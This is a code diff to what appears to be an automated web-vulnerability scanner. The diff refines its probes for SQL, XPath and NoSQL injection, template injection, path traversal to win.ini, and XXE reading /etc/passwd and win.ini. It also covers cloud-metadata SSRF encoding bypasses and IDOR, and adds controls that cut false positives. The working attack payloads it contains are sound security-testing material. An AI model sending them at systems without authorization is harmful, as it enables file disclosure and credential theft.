@@ -36,8 +36,10 @@ export interface AttackSuiteResult {
   coverage: { catalog: number; active: number; passive: number; manual: number; confirmed: number };
 }
 
-const DB_ERROR_RE = /sql syntax|you have an error in your sql|unterminated quoted string|syntax error at or near|pg::|postgres(?:ql)? error|prisma(?:client)?(?:known)?(?:request)?error|mongoservererror|mongodb.*error|sqlite3? error|mysql2? error|ORA-\d{5}|SQLSTATE/i;
+const DB_ERROR_RE = /sql syntax|you have an error in your sql|unterminated quoted string|syntax error at or near|pg::|postgres(?:ql)? error|prisma(?:client)?(?:known)?(?:request)?error|mongoservererror|mongodb.*error|sqlite3? error|mysql2? error|SqliteError|SQLITE_ERROR|ORA-\d{5}|SQLSTATE/i;
 const PASSWD_RE = /root:.*:0:0:/;
+// Windows counterpart of PASSWD_RE: win.ini always starts with one of these section headers.
+const WIN_INI_RE = /\[fonts\]|for 16-bit app support|\[extensions\]/i;
 const JWT_RE = /eyJ[A-Za-z0-9_-]{8,}\.eyJ[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]{4,}/g;
 const METADATA_RE = /ami-id|instance-id|iam\/security-credentials|AccessKeyId|SecretAccessKey/i;
 
@@ -72,6 +74,8 @@ export async function runAttackSuite(ctx: AttackContext): Promise<AttackSuiteRes
   const report = (attackId: number, o: {
     endpoint: string; method: string; payload: string; res?: ProbeResultLike | null;
     detail: string; severity?: Severity; confidence?: RawFinding["confidence"]; middlewares?: string[];
+    /** Optional title override when the catalog name is more specific than the evidence (e.g. engine not Jinja2). */
+    name?: string;
   }) => {
     const tech = attackById.get(attackId);
     if (!tech) return;
@@ -86,7 +90,7 @@ export async function runAttackSuite(ctx: AttackContext): Promise<AttackSuiteRes
       cwe: tech.cwe,
       confidence: o.confidence ?? "confirmed",
       severity: o.severity ?? tech.severity,
-      title: `[#${attackId}] ${tech.name} — ${o.endpoint}`,
+      title: `[#${attackId}] ${o.name ?? tech.name} — ${o.endpoint}`,
       method: o.method,
       endpoint: o.endpoint,
       evidence: {
@@ -179,7 +183,17 @@ export async function runAttackSuite(ctx: AttackContext): Promise<AttackSuiteRes
           const trueRes = await getRes(withParams(path, { [p]: "' or '1'='1" }));
           const falseRes = await getRes(withParams(path, { [p]: "' or '1'='2" }));
           if (trueRes && falseRes && trueRes.status !== 404 && trueRes.text.length > falseRes.text.length * 1.5 && trueRes.text.length > 40) {
-            report(19, { endpoint: path, method: "GET", payload: `GET ${path}?${p}=' or '1'='1  vs  ' or '1'='2`, res: trueRes, detail: `XPath-style tautology returned ${trueRes.text.length} bytes vs ${falseRes.text.length} for the false variant — the predicate appears to be evaluated against an XML store.` });
+            // A tautology differential alone cannot tell SQL from XPath. Attribute it by response type:
+            // an XML document -> XPath (#19); anything else -> boolean-based SQLi (#3), since the quote
+            // closes a string literal and the OR-clause is evaluated by the database.
+            const tautPayload = `GET ${path}?${p}=' or '1'='1  vs  ' or '1'='2`;
+            const diff = `tautology returned ${trueRes.text.length} bytes vs ${falseRes.text.length} for the false variant`;
+            const isXml = /xml/i.test(trueRes.headers.get("content-type") ?? "") || /^\s*<\?xml|^\s*</.test(trueRes.text);
+            if (isXml) {
+              report(19, { endpoint: path, method: "GET", payload: tautPayload, res: trueRes, detail: `XPath: ${diff} and the response is an XML document — the predicate is evaluated against an XML store.` });
+            } else {
+              report(3, { endpoint: path, method: "GET", payload: tautPayload, res: trueRes, detail: `Boolean-based SQLi: ${diff}. The response is not XML, so this is SQL (a closed string literal plus OR-clause), not XPath.` });
+            }
             xpathDone = true;
           }
         }
@@ -219,7 +233,11 @@ export async function runAttackSuite(ctx: AttackContext): Promise<AttackSuiteRes
       const cleanRes = await getRes(withParams(path, { [p]: "dh-nonexistent-zzz-9" }));
       const neUrl = `${base}${path.startsWith("/") ? path : "/" + path}?${encodeURIComponent(p + "[$ne]")}=null`;
       const neRes = await getRes(neUrl);
-      if (cleanRes && neRes && neRes.status === 200 && neRes.text.length > cleanRes.text.length * 1.5 + 20 && /^\s*[[{]/.test(neRes.text)) {
+      // Control: an unknown bracket key. If the server ignores brackets (plain query parsing),
+      // "$ne" and the control return the same unfiltered data — the signal is an artifact, not an operator.
+      const bogusRes = await getRes(`${base}${path.startsWith("/") ? path : "/" + path}?${encodeURIComponent(p + "[dhbogus]")}=null`);
+      const operatorHonoured = !!neRes && !!bogusRes && neRes.text !== bogusRes.text;
+      if (cleanRes && neRes && operatorHonoured && neRes.status === 200 && neRes.text.length > cleanRes.text.length * 1.5 + 20 && /^\s*[[{]/.test(neRes.text)) {
         report(9, { endpoint: path, method: "GET", payload: `GET ${path}?${p}[$ne]=null`, res: neRes, detail: `NoSQL operator probe: nonsense id returned ${cleanRes.text.length} bytes but ${p}[$ne]=null returned ${neRes.text.length} bytes of data — query operators reach the query layer.` });
       } else passed.push("#9 NoSQLi: $ne operator probe returned no extra data");
     }
@@ -286,7 +304,19 @@ export async function runAttackSuite(ctx: AttackContext): Promise<AttackSuiteRes
         for (const [id, tpl] of syntaxes) {
           const res = await getRes(withParams(path, { [p]: tpl }));
           if (res && res.status !== 404 && res.text.includes(prod) && !res.text.includes(tpl)) {
-            report(id, { endpoint: path, method: "GET", payload: `GET ${path}?${p}=${tpl}`, res, detail: `SSTI canary: ${a}×${b} computed to ${prod} server-side (payload not merely reflected) — user input reaches a template/expression engine.` });
+            // Engine hint: Jinja2 evaluates "DH"*2 to "DHDH"; JavaScript evaluates it to "NaN".
+            let name: string | undefined;
+            let engine = "";
+            if (id === 14 && tpl.startsWith("{{")) {
+              const eng = await getRes(withParams(path, { [p]: `{{"DH"*2}}` }));
+              if (eng?.text.includes("DHDH")) engine = "Jinja2/Python-style";
+              else if (eng?.text.includes("NaN")) {
+                engine = "JavaScript";
+                name = "Server-Side Template Injection ({{ }} evaluated as JavaScript)";
+              }
+            }
+            const engineNote = engine ? `Engine hint: ${engine}.` : "Engine not identified.";
+            report(id, { endpoint: path, method: "GET", payload: `GET ${path}?${p}=${tpl}`, res, name, detail: `SSTI canary: ${a}×${b} computed to ${prod} server-side (payload not merely reflected) — user input reaches a template/expression engine. ${engineNote}` });
             done = true;
             break;
           }
@@ -557,12 +587,14 @@ export async function runAttackSuite(ctx: AttackContext): Promise<AttackSuiteRes
 
   // ---------- #71 horizontal IDOR (non-sensitive routes; sensitive ones covered by Test 2) ----------
   {
+    // Same body once the requested id is masked = generic response that merely echoes the id, not per-object data.
+    const sameModuloId = (a: string, b: string) => a.replace(/\b1\b/g, "#") === b.replace(/\b2\b/g, "#");
     for (const route of routes.filter((r) => /[:{]/.test(r.path) && r.method === "GET" && !/admin|users|orders/i.test(r.path)).slice(0, 4)) {
       const one = fillParams(route.path, "1");
       const many = fillParams(route.path, "2");
       const r1 = await getRes(`${base}${one}`);
       const r2 = await getRes(`${base}${many}`);
-      if (r1 && r2 && r1.status === 200 && r2.status === 200 && /^\s*[{[]/.test(r2.text) && r2.text.includes('"2"') === false && snippet(r2.text) !== snippet(r1.text)) {
+      if (r1 && r2 && r1.status === 200 && r2.status === 200 && /^\s*[{[]/.test(r2.text) && r2.text.includes('"2"') === false && snippet(r2.text) !== snippet(r1.text) && !sameModuloId(r1.text, r2.text)) {
         // Data for an arbitrary id without any auth = horizontal IDOR surface.
         report(71, { endpoint: one, method: "GET", payload: `GET ${many} (no credentials)`, res: r2, detail: `Unauthenticated requests return per-object data for arbitrary ids (id=1 and id=2 both 200 with different bodies) — object-level authorization is not enforced on this route.` });
         break;
@@ -595,6 +627,15 @@ export async function runAttackSuite(ctx: AttackContext): Promise<AttackSuiteRes
             if (id === 76) travDone = true;
             if (id === 77) encDone = true;
             if (id === 78) lfiDone = true;
+          }
+        }
+        // Windows: no /etc/passwd there, so try win.ini at increasing traversal depth until it is read.
+        for (let d = 1; d <= 8 && !travDone; d++) {
+          const tpl = "../".repeat(d) + "Windows/win.ini";
+          const res = await getRes(withParams(path, { [p]: tpl }));
+          if (res && res.status !== 404 && WIN_INI_RE.test(res.text)) {
+            report(76, { endpoint: path, method: "GET", payload: `GET ${path}?${p}=${tpl}`, res, detail: `Response contains Windows win.ini content at traversal depth ${d} — unsanitized path reaches the filesystem.` });
+            travDone = true;
           }
         }
         if (!lfiDone) {
@@ -690,6 +731,29 @@ export async function runAttackSuite(ctx: AttackContext): Promise<AttackSuiteRes
 
   // ---------- #94 SSRF encoding bypasses ----------
   {
+    // ---------- #91 SSRF (basic) — loopback proof, needs no external host or cloud metadata ----------
+    // If the endpoint fetches a URL we give it, asking for the target's own "/" must return exactly
+    // what a direct GET "/" returns. A bogus URL must differ, so an ignored parameter cannot pass.
+    {
+      const direct = await getRes(`${base}/`);
+      const bogusUrl = `${base}/dh-nonexistent-${canary("SSRF")}`;
+      let ssrfDone = false;
+      for (const route of byHint(routes.filter((r) => r.method === "GET"), /fetch|url|proxy|feed|image|webhook|remote/i).slice(0, 4)) {
+        if (ssrfDone || !direct) break;
+        const path = paramRoute(route);
+        for (const p of ["url", "fetch", "src", "feed", "imageUrl"]) {
+          const self = await getRes(withParams(path, { [p]: `${base}/` }));
+          if (!self || self.status !== 200 || self.text !== direct.text) continue;
+          const control = await getRes(withParams(path, { [p]: bogusUrl }));
+          if (control && control.text === self.text) continue;
+          report(91, { endpoint: path, method: "GET", payload: `GET ${path}?${p}=${base}/`, res: self, detail: `Server-side fetch proven: ?${p}=<target's own /> returned the same ${self.text.length} bytes as a direct GET /, while a bogus URL returned different content — the server requested the URL we supplied (loopback SSRF).` });
+          ssrfDone = true;
+          break;
+        }
+      }
+      if (!ssrfDone) passed.push("#91 SSRF (basic): loopback fetch via URL parameter not observed");
+    }
+
     const metaForms = ["http://2852039166/latest/meta-data/", "http://0xa9fea9fe/latest/meta-data/", "http://[::ffff:a9fe:a9fe]/latest/meta-data/"];
     let done = false;
     for (const route of byHint(routes.filter((r) => r.method === "GET"), /fetch|url|proxy|feed|image|webhook|remote/i).slice(0, 4)) {
@@ -712,17 +776,26 @@ export async function runAttackSuite(ctx: AttackContext): Promise<AttackSuiteRes
 
   // ---------- #95 XXE ----------
   {
-    const xmlBody = `<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r><v>&xxe;</v></r>`;
+    const xmlProbes: Array<[string, RegExp, string]> = [
+      ["file:///etc/passwd", PASSWD_RE, "/etc/passwd"],
+      ["file:///C:/Windows/win.ini", WIN_INI_RE, "C:\\Windows\\win.ini"],
+    ];
+    let xxeDone = false;
     for (const route of postRoutes.slice(0, 3)) {
+      if (xxeDone) break;
       const path = fillParams(route.path);
-      checks++;
-      const res = await probe(`${base}${path}`, { method: "POST", headers: { "content-type": "application/xml", accept: "application/json,text/html" }, body: xmlBody });
-      if (res && res.status !== 404 && PASSWD_RE.test(res.text) && !DB_ERROR_RE.test(res.text)) {
-        report(95, { endpoint: path, method: "POST", payload: `POST ${path} XXE file:///etc/passwd entity`, res, detail: "External XML entity was resolved to /etc/passwd content — XXE file disclosure confirmed." });
-        break;
+      for (const [uri, sig, label] of xmlProbes) {
+        const xmlBody = `<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "${uri}">]><r><v>&xxe;</v></r>`;
+        checks++;
+        const res = await probe(`${base}${path}`, { method: "POST", headers: { "content-type": "application/xml", accept: "application/json,text/html" }, body: xmlBody });
+        if (res && res.status !== 404 && sig.test(res.text) && !DB_ERROR_RE.test(res.text)) {
+          report(95, { endpoint: path, method: "POST", payload: `POST ${path} XXE ${uri} entity`, res, detail: `External XML entity was resolved to ${label} content — XXE file disclosure confirmed.` });
+          xxeDone = true;
+          break;
+        }
       }
     }
-    if (!confirmedIds.has(95)) passed.push("#95 XXE: external entity never resolved to file content");
+    if (!confirmedIds.has(95)) passed.push("#95 XXE: external entity never resolved to /etc/passwd or win.ini content");
   }
 
   // ---------- #104 already (host probe); #109 mass assignment ----------
